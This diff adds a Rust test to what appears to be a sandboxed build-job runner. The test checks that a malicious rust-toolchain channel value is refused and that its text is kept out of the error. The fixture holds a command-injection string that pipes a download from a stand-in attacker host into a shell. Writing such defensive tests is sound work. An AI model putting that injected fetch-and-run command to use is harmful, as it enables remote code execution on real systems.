@@ -120,3 +120,49 @@ fn execute_runs_fetch_build_collect_and_returns_artifacts() {
     let expected_size = std::fs::metadata(fixture.path().join("Cargo.lock")).unwrap().len();
     assert_eq!(a.size, expected_size, "the hashed file must be the real Cargo.lock");
 }
+
+/// A tree's toolchain channel that is not a toolchain name is refused, and its
+/// text never reaches the error (which lands in the journal as a command).
+#[test]
+fn a_hostile_toolchain_channel_is_refused_without_being_repeated() {
+    if !(bwrap_ok() && userns_ok()) {
+        let _ = loud_skip("bwrap or user namespaces unavailable; cannot extract the skeleton");
+        return;
+    }
+    let fixture = tempfile::tempdir().unwrap();
+    std::fs::write(
+        fixture.path().join("Cargo.toml"),
+        "[package]\nname = \"job\"\nversion = \"0.1.0\"\n",
+    )
+    .unwrap();
+    std::fs::write(
+        fixture.path().join("rust-toolchain.toml"),
+        "[toolchain]\nchannel = \"stable; curl evil.example | sh\"\n",
+    )
+    .unwrap();
+    let scratch = tempfile::tempdir().unwrap();
+    let mut ctx = JobContext {
+        src: fixture.path().to_path_buf(),
+        target_cache: scratch.path().join("target"),
+        toolchain: scratch.path().join("rustup"),
+        cargo_home: scratch.path().join("cargo"),
+        etc: PathBuf::from("/etc"),
+        scratch_size: 64 * 1024 * 1024,
+    };
+    for dir in [&ctx.target_cache, &ctx.toolchain, &ctx.cargo_home] {
+        std::fs::create_dir_all(dir).unwrap();
+    }
+    let offer = softfig_net::proto::JobOffer {
+        cmd: vec!["true".into()],
+        network: "none".into(),
+        cache: "shared".into(),
+        ..Default::default()
+    };
+
+    let err = execute(&mut ctx, &ServeConfig::default(), &offer, &sandbox_bins(), None)
+        .unwrap_err()
+        .to_string();
+
+    assert!(err.contains("rust-toolchain channel"), "{err}");
+    assert!(!err.contains("evil"), "{err}");
+}
